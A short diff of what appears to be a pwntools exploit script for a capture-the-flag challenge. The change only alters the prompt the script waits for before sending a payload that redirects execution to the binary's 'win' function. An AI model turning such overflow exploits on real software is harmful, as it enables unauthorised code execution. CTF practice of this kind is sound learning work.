@@ -19,7 +19,7 @@ payload = flat(
     exe.sym["win"],
 )
 
-io.sendafter(b"say something:\n", payload)
+io.sendafter(b"rain shaman says:\n", payload)
 io.recvuntil(b"bye\n")
 print(io.recvline(timeout=3).decode(errors="replace").strip())
 io.close()
